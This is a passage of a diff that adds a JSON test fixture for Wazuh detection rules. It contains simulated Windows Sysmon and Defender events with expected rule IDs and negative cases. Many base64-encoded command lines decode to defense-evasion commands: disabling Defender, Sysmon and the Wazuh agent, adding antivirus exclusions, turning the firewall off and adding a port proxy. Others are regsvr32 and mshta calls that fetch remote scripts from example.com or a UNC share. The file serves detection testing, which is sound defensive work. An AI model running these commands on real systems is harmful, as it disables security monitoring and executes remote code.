+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000064}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "c2MgY29uZmlnIFdpbkRlZmVuZCBzdGFydD0gZGlzYWJsZWQ="
+    }
+   },
+   "expect_rule": "134020",
+   "note": "sc config disabled",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000065}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000066}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtYyAiU2V0LVNlcnZpY2UgLU5hbWUgV2luRGVmZW5kIC1TdGFydHVwVHlwZSBEaXNhYmxlZCI="
+    }
+   },
+   "expect_rule": "134020",
+   "note": "Set-Service disabled",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000067}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000068}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "sc config WinDefend start= auto"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: setting Defender to automatic"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000069}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000070}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "sc start wuauserv"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: sc start wuauserv (site example)"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000071}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\net.exe",
+     "OriginalFileName": "net.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000072}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "net stop ExampleSvc"
+    }
+   },
+   "expect_rule": "134095",
+   "note": "negative: net stop of an ordinary service ends at the discovery base (net.exe), not 134020",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000073}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\fltMC.exe",
+     "OriginalFileName": "fltMC.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000074}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "Zmx0bWMgdW5sb2FkIFN5c21vbkRydg=="
+    }
+   },
+   "expect_rule": "134021",
+   "note": "fltmc unload SysmonDrv",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000075}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000076}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "c2MuZXhlIGNvbmZpZyBXYXp1aFN2YyBzdGFydD0gZGlzYWJsZWQ="
+    }
+   },
+   "expect_rule": "134021",
+   "note": "Wazuh agent disabled",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000077}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\Sysmon64.exe",
+     "OriginalFileName": "Sysmon64.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000078}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "U3lzbW9uNjQuZXhlIC11IGZvcmNl"
+    }
+   },
+   "expect_rule": "134021",
+   "note": "Sysmon uninstalled",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000079}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000080}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "sc.exe query WazuhSvc"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: querying the Wazuh service"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "16",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "Configuration": "C:\\Sysmon\\sysmonconfig.xml",
+     "ConfigurationFileHash": "SHA256=00"
+    }
+   },
+   "expect_rule": "134025",
+   "note": "Sysmon configuration changed",
+   "expect_level": 8
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "4",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "State": "Stopped",
+     "Version": "15.15",
+     "SchemaVersion": "4.90"
+    }
+   },
+   "expect_rule": "134026",
+   "note": "Sysmon stopped",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "4",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "State": "Started",
+     "Version": "15.15",
+     "SchemaVersion": "4.90"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: Sysmon started"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "255",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ID": "IMAGE_LOAD",
+     "Description": "Failed to find process image name"
+    },
+    "level": "2"
+   },
+   "expect_rule": "134027",
+   "note": "IMAGE_LOAD race, quiet",
+   "expect_level": 2
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "255",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ID": "IMAGE_LOAD",
+     "Description": "Failed to find process image name"
+    },
+    "level": "2"
+   },
+   "expect_rule": "134027",
+   "note": "9 IMAGE_LOAD errors in a row: 61643 no longer fires (they leave 61602 correlation list)",
+   "expect_level": 2,
+   "repeat": 9
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "255",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ID": "DriverCommunication",
+     "Description": "Failed to communicate with the driver"
+    },
+    "level": "2"
+   },
+   "expect_rule": "134028",
+   "note": "other Sysmon error",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "255",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ID": "IMAGE_LOAD",
+     "Description": "Failed to open the image file"
+    },
+    "level": "2"
+   },
+   "expect_rule": "134029",
+   "note": "IMAGE_LOAD with another description",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000081}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000082}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtYyAiQWRkLU1wUHJlZmVyZW5jZSAtRXhjbHVzaW9uUGF0aCBDOlxVc2Vyc1xQdWJsaWMi"
+    }
+   },
+   "expect_rule": "134030",
+   "note": "Add-MpPreference exclusion",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000083}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000084}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "powershell -c \"Set-MpPreference -SignatureUpdateInterval 4\""
+    }
+   },
+   "expect_rule": "92007",
+   "note": "negative: other Defender setting stays at built-in 92007",
+   "expect_level": 3
+  },
+  {
+   "win": {
+    "channel": "Microsoft-Windows-Windows Defender/Operational",
+    "provider": "Microsoft-Windows-Windows Defender",
+    "level": "4",
+    "event_id": "5007",
+    "data": {
+     "Product Name": "Microsoft Defender Antivirus",
+     "Product Version": "4.18.1",
+     "Old Value": "",
+     "New Value": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\Users\\Public = 0x0"
+    }
+   },
+   "expect_rule": "134031",
+   "note": "5007 exclusion added",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "channel": "Microsoft-Windows-Windows Defender/Operational",
+    "provider": "Microsoft-Windows-Windows Defender",
+    "level": "4",
+    "event_id": "5007",
+    "data": {
+     "Product Name": "Microsoft Defender Antivirus",
+     "Product Version": "4.18.1",
+     "Old Value": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\CoreService\\WdConfigHash = 0xF5423901",
+     "New Value": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\CoreService\\WdConfigHash = 0x5B2F59C0"
+    }
+   },
+   "expect_rule": "62154",
+   "note": "negative: WdConfigHash change (site example) stays at 62154",
+   "expect_level": 5
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000085}",
+     "ProcessId": "55",
+     "Image": "C:\\Windows\\System32\\reg.exe",
+     "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\Temp",
+     "Details": "DWORD (0x00000000)",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "134032",
+   "note": "registry exclusion",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "13",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "EventType": "SetValue",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000086}",
+     "ProcessId": "55",
+     "Image": "C:\\Windows\\System32\\..\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe",
+     "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Signature Updates\\SignatureType",
+     "Details": "DWORD (0x00000001)",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: Defender writing its own settings"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000087}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\netsh.exe",
+     "OriginalFileName": "netsh.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000088}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "bmV0c2ggYWR2ZmlyZXdhbGwgc2V0IGFsbHByb2ZpbGVzIHN0YXRlIG9mZg=="
+    }
+   },
+   "expect_rule": "134035",
+   "note": "netsh firewall off (under 92042)",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000089}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\netsh.exe",
+     "OriginalFileName": "netsh.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000090}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "bmV0c2ggZmlyZXdhbGwgc2V0IG9wbW9kZSBtb2RlPWRpc2FibGU="
+    }
+   },
+   "expect_rule": "134035",
+   "note": "legacy netsh firewall off",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000091}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\netsh.exe",
+     "OriginalFileName": "netsh.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000092}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "netsh advfirewall show allprofiles"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: show firewall"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000093}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000094}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtYyAiU2V0LU5ldEZpcmV3YWxsUHJvZmlsZSAtUHJvZmlsZSBEb21haW4sUHVibGljLFByaXZhdGUgLUVuYWJsZWQgRmFsc2Ui"
+    }
+   },
+   "expect_rule": "134036",
+   "note": "Set-NetFirewallProfile off",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000095}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000096}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "powershell -c \"Set-NetFirewallProfile -Profile Domain -Enabled True\""
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: firewall on"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000097}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\netsh.exe",
+     "OriginalFileName": "netsh.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000098}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "bmV0c2ggaW50ZXJmYWNlIHBvcnRwcm94eSBhZGQgdjR0b3Y0IGxpc3RlbnBvcnQ9ODQ0MyBsaXN0ZW5hZGRyZXNzPTAuMC4wLjAgY29ubmVjdHBvcnQ9NDQzIGNvbm5lY3RhZGRyZXNzPTE5Mi4wLjIuMTA="
+    }
+   },
+   "expect_rule": "134037",
+   "note": "portproxy add",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000099}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\netsh.exe",
+     "OriginalFileName": "netsh.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000100}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "netsh interface portproxy show all"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: portproxy show"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000101}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\cmd.exe",
+     "OriginalFileName": "Cmd.Exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000102}",
+     "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\"",
+     "CommandLine": "cmd.exe /c echo test"
+    }
+   },
+   "expect_rule": "134040",
+   "note": "Word started cmd",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000103}",
+     "ProcessId": "4242",
+     "Image": "C:\\Users\\Public\\x.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000104}",
+     "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE\"",
+     "CommandLine": "x.exe -nop"
+    }
+   },
+   "expect_rule": "134041",
+   "note": "Excel started renamed PowerShell",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000105}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\splwow64.exe",
+     "OriginalFileName": "splwow64.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000106}",
+     "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\"",
+     "CommandLine": "splwow64.exe 8192"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: Word printing (splwow64)"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000107}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\cmd.exe",
+     "OriginalFileName": "Cmd.Exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000108}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "\"C:\\Windows\\explorer.exe\"",
+     "CommandLine": "cmd.exe /c dir"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: cmd from Explorer"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000109}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\regsvr32.exe",
+     "OriginalFileName": "regsvr32.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000110}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cmVnc3ZyMzIgL3MgL24gL3UgL2k6aHR0cHM6Ly9leGFtcGxlLmNvbS94LnNjdCBzY3JvYmouZGxs"
+    }
+   },
+   "expect_rule": "134045",
+   "note": "regsvr32 Squiblydoo",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000111}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\regsvr32.exe",
+     "OriginalFileName": "regsvr32.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000112}",
+     "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\svchost.exe\"",
+     "CommandLine": "regsvr32.exe /s C:\\Windows\\System32\\PrintConfig.dll"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: regsvr32 PrintConfig.dll (site example)"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000113}",
+     "ProcessId": "4242",
+     "Image": "C:\\ProgramData\\r.exe",
+     "OriginalFileName": "REGSVR32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000114}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "ci5leGUgL3MgL2k6XFwxOTIuMC4yLjVcc2hhcmVceC5zY3Q="
+    }
+   },
+   "expect_rule": "134046",
+   "note": "renamed regsvr32 /i: UNC",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000115}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "mshta.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000116}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "bXNodGEuZXhlIGh0dHBzOi8vZXhhbXBsZS5jb20vYS5odGE="
+    }
+   },
+   "expect_rule": "134047",
+   "note": "mshta URL",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000117}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "mshta.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000118}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "bXNodGEgdmJzY3JpcHQ6Q3JlYXRlT2JqZWN0KCJXU2NyaXB0LlNoZWxsIikuUnVuKCJjYWxjIikod2luZG93LmNsb3NlKQ=="
+    }
+   },
+   "expect_rule": "134047",
+   "note": "mshta inline vbscript",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000119}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "mshta.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000120}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "\"C:\\Windows\\explorer.exe\"",
+     "CommandLine": "mshta.exe \"C:\\Program Files\\App\\help.hta\""
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: mshta of an installed HTA"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000121}",
+     "ProcessId": "4242",
+     "Image": "C:\\ProgramData\\m.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000122}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
